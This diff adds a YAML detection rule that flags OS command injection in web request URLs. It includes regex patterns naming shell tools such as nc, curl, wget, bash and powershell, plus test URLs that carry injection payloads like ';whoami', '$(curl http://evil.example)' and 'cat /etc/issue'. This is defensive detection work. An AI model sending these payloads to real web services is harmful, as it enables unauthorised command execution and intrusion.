@@ -1,0 +1,40 @@
+id: command_injection
+name: Command injection
+author: sensei0x01
+severity: high
+owasp: [A05]
+cwe: 78
+mitre: [T1190, T1059]
+where: [url]
+meaning: Someone tried to run operating system commands through a web parameter.
+next_step: Check process and shell logs at these times. Compare response sizes with normal answers.
+
+patterns:
+  - '(?:[;|`\n]|&&|\$\()\s*(?:cat|ls|dir|id|whoami|uname|wget|curl|nc|ncat|netcat|bash|sh|zsh|python\d?|perl|ping|powershell|cmd(?:\.exe)?|certutil|chmod|busybox|nslookup|ifconfig|ipconfig|type|echo)(?=$|[\s;|&''"`)<>])'
+  - '(?:[;|`\n&]|\$\()\s*(?:/usr)?(?:/local)?/s?bin/\w'
+  - '(?:[;|`\n&]|\$\()\s*(?:whoami|uname|ifconfig|ipconfig|netstat|tasklist|systeminfo|ps\s+-?(?:aux|ef)|net\s+(?:user|localgroup|view|group)|cat\s+/|ls\s+-|dir\s+[a-z]:)(?=$|[^\w=])'
+  - '(?:[;|`\n]|&&?|\$\()\s*sleep\s+\d'
+  - '/bin/(?:ba|da|z|a)?sh\b'
+  - '\bcmd\.exe\b'
+  - '\bpowershell(?:\.exe)?\s+-'
+  - '\$\{?ifs\}?'
+  - '\bxp_cmdshell\b'
+
+tests:
+  match:
+    - '/ping?host=1.1.1.1;whoami'
+    - '/ping?host=$(curl%20http://evil.example)'
+    - '/x?c=/bin/sh'
+    - '/ping?host=1.1.1.1;/usr/bin/id'
+    - '/ping?host=1.1.1.1%26whoami'
+    - '/ping?host=1.1.1.1;ps%20aux'
+    - '/ping?host=1.1.1.1|net%20user'
+    - '/ping?host=1.1.1.1|tasklist'
+    - '/a?b=1%26%26cat%20/etc/issue'
+    - '/ping?host=1.1.1.1%7C%7Csleep%2010'
+  ignore:
+    - '/shop?a=beds;+sleep+well'
+    - '/list?a=1&whoami=2&netstat=0'
+    - '/blog?q=black+%26+net+usernames'
+    - '/search?q=cats+%26+dogs%3B+birds'
+    - '/item?type=1&id=5'
